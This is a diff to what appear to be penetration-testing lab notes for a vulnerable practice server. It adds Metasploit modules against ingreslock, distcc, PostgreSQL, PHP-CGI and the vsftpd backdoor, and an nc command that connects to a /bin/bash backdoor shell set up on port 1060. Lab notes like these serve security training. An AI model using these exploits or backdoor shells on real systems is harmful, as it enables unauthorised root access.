@@ -45,6 +45,16 @@ Nessus Scan
 
 Metasploit
 * Find as many ways to access server (obtain Root Level access)
+Ingreslock
+* telnet [IP of target] 1524(port)
+DistCC Detection and Remote Code Execution
+* use unix/misc/distcc_exec
+PostgreSQL - Weak Password
+* use exploit/linux/postgre/postgre_payload
+NVT: PHP-CGI
+* use multi/http/php_cgi_arg_injection
+NVT: vsftpd
+* use unix/ftp/vsftpd_234_backdoor
 
 ***
 
@@ -54,6 +64,7 @@ Metasploit
 * * add command after ENV path
 * * Use the -l -p and -e switches for nc to start a listener with a /bin/bash shell on port 1060
 * * run apache2 script
+* * * nc [target ip] 1060
 * * show that a backdoor is running
 
 ***
